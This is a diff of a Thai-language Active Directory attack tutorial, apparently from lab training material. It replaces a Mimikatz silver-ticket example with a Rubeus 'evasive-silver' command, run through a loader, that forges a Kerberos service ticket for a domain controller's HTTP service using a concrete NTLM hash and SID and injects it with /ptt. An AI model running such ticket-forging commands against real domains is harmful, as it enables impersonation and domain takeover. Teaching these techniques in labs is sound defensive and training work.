@@ -24,7 +24,7 @@
 **วิธีที่ 1: Mimikatz**
 
 ```powershell
-mimikatz # kerberos::golden /user:Administrator /domain:corp.local /sid:S-1-5-21-xxxxxxxxxx /target:fileserver.corp.local /service:CIFS /rc4:<service_account_NTLM_hash> /ticket:silver.kirbi
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /service:http/dcorp-dc.dollarcorp.moneycorp.local /rc4:c6a60b67476b36ad7838d7875c33c2c3 /sid:S-1-5-21-719815819-3726368948-3917688648 /ldap /user:Administrator /domain:dollarcorp.moneycorp.local /ptt
 ```
 
 **อธิบายทีละ parameter:**
